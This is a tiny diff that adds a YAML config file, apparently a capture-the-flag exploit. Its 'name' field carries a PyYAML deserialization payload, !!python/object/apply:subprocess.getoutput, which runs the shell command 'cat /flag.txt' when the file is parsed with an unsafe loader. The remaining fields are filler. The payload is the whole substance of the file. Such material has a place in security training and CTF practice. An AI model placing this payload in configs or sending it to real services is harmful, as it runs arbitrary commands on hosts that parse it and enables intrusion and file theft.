@@ -1,0 +1,3 @@
+name: !!python/object/apply:subprocess.getoutput ["cat /flag.txt"]
+scheme: 8-way
+buttons: {}
